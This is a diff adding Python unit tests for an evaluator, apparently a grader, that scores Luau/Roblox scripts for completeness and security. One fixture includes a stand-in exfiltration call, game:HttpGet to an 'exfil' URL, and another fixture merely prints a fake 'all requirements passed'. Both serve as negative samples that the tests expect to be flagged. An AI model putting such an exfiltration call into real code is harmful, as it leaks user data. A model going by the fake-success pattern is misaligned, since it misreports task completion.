@@ -28,6 +28,31 @@ LUAU_CANDIDATES = (
 LUAU = next((candidate for candidate in LUAU_CANDIDATES if isinstance(candidate, pathlib.Path) and candidate.is_file()), None)
 
 
+def _path_expr(path: str) -> str:
+    parts = [item for item in path.split(".") if item]
+    if parts and parts[0] == "Workspace":
+        expr = "workspace"
+        tail = parts[1:]
+    elif parts and parts[0] == "PlayerGui":
+        expr = 'game:GetService("Players").LocalPlayer:WaitForChild("PlayerGui")'
+        tail = parts[1:]
+    elif parts and parts[0] == "LocalPlayer":
+        expr = 'game:GetService("Players").LocalPlayer'
+        tail = parts[1:]
+    else:
+        expr = "workspace"
+        tail = parts
+    for segment in tail:
+        expr = f"{expr}:WaitForChild({segment!r})"
+    return expr
+
+
+def _signal(kind: str) -> str:
+    if kind == "prompt":
+        return "Triggered"
+    return "Activated"
+
+
 @unittest.skipUnless(LUAU is not None, "official Luau runtime not installed")
 class ExternalScriptEvaluationWorkflowTests(unittest.TestCase):
     def test_external_script_workflow_returns_structured_sections(self):
@@ -65,6 +90,116 @@ class ExternalScriptEvaluationWorkflowTests(unittest.TestCase):
             self.assertIn("negativeExamples", result)
             self.assertTrue(result["negativeExamples"].get("placeholderDetected"))
             self.assertTrue(result["negativeExamples"].get("fabricatedSuccessDetected"))
+
+    def test_accepts_alternative_valid_implementations(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            root = pathlib.Path(tmp)
+            packages = root / "packages"
+            PKG.build_packages(packages, architecture_id="resource-management")
+            package_dir = packages / "resource-management"
+
+            script_a = root / "valid_a.lua"
+            script_a.write_text(
+                "\n".join([
+                    "local prompt = workspace:WaitForChild('Rewards'):WaitForChild('Daily'):WaitForChild('ClaimPrompt')",
+                    "local state = workspace:WaitForChild('RuntimeState'):WaitForChild('Data_DailyClaims')",
+                    "prompt.Triggered:Connect(function()",
+                    "  state.Value = state.Value + 1",
+                    "end)",
+                ]) + "\n",
+                encoding="utf-8",
+            )
+
+            script_b = root / "valid_b.lua"
+            script_b.write_text(
+                "\n".join([
+                    "local function attach(target, stateRef)",
+                    "  local function advance()",
+                    "    stateRef.Value = (stateRef.Value or 0) + 1",
+                    "  end",
+                    "  target.Triggered:Connect(advance)",
+                    "end",
+                    "local prompt = workspace:WaitForChild('Rewards'):WaitForChild('Daily'):WaitForChild('ClaimPrompt')",
+                    "local dataStore = workspace:WaitForChild('RuntimeState'):WaitForChild('Data_DailyClaims')",
+                    "attach(prompt, dataStore)",
+                ]) + "\n",
+                encoding="utf-8",
+            )
+
+            result_a = EVAL.evaluate_external_script(script_a, package_dir, LUAU, include_negative_examples=False)
+            result_b = EVAL.evaluate_external_script(script_b, package_dir, LUAU, include_negative_examples=False)
+
+            self.assertEqual(result_a["acceptance"]["completeness"], 1.0)
+            self.assertEqual(result_b["acceptance"]["completeness"], 1.0)
+            self.assertEqual(len(result_a["defects"]), 0)
+            self.assertEqual(len(result_b["defects"]), 0)
+
+    def test_rejects_incomplete_and_misleading_implementations(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            root = pathlib.Path(tmp)
+            packages = root / "packages"
+            PKG.build_packages(packages, architecture_id="resource-management")
+            package_dir = packages / "resource-management"
+
+            incomplete = root / "incomplete.lua"
+            incomplete.write_text(
+                "\n".join([
+                    "local prompt = workspace:WaitForChild('Rewards'):WaitForChild('Daily'):WaitForChild('ClaimPrompt')",
+                    "local state = workspace:WaitForChild('RuntimeState'):WaitForChild('Data_DailyClaims')",
+                    "local _ = prompt.Name .. ':' .. tostring(state.Value)",
+                ]) + "\n",
+                encoding="utf-8",
+            )
+
+            misleading = root / "misleading.lua"
+            misleading.write_text(
+                "print('all requirements passed')\n",
+                encoding="utf-8",
+            )
+
+            incomplete_result = EVAL.evaluate_external_script(incomplete, package_dir, LUAU, include_negative_examples=False)
+            misleading_result = EVAL.evaluate_external_script(misleading, package_dir, LUAU, include_negative_examples=False)
+
+            self.assertLess(incomplete_result["acceptance"]["completeness"], 1.0)
+            self.assertLess(misleading_result["acceptance"]["completeness"], 1.0)
+            self.assertTrue(any(item.get("id") == "acceptance" for item in incomplete_result["defects"]))
+            self.assertTrue(any(item.get("id") == "acceptance" for item in misleading_result["defects"]))
+
+    def test_flags_security_and_cleanup_risks(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            root = pathlib.Path(tmp)
+            packages = root / "packages"
+            PKG.build_packages(packages, architecture_id="inventory")
+            package_dir = packages / "inventory"
+
+            package = EVAL._load_package(package_dir)
+            interface = next(item for item in package["interfaces"] if isinstance(item, dict))
+            transition = next(item for item in package["transitions"] if isinstance(item, dict))
+
+            iface_expr = _path_expr(interface["path"])
+            transition_path = transition.get("path") or f"Workspace.RuntimeState.{transition['key'].replace('.', '_')}"
+            state_expr = _path_expr(transition_path)
+            signal = _signal(interface.get("kind") or "gui")
+
+            risky = root / "risky.lua"
+            risky.write_text(
+                "\n".join([
+                    f"local control = {iface_expr}",
+                    f"local state = {state_expr}",
+                    f"control.{signal}:Connect(function()",
+                    "  state.Value = (state.Value or 0) + 1",
+                    "  local g = Instance.new('ScreenGui')",
+                    "  g.Parent = game:GetService('Players').LocalPlayer:WaitForChild('PlayerGui')",
+                    "end)",
+                    "local _ = game:HttpGet('https://example.com/exfil')",
+                ]) + "\n",
+                encoding="utf-8",
+            )
+
+            result = EVAL.evaluate_external_script(risky, package_dir, LUAU, include_negative_examples=False)
+            self.assertFalse(result["securityPrivacy"]["ok"])
+            self.assertGreater(len(result["securityPrivacy"]["findings"]), 0)
+            self.assertTrue(any(item.get("id") in {"security", "cleanup"} for item in result["defects"]))
 
 
 if __name__ == "__main__":
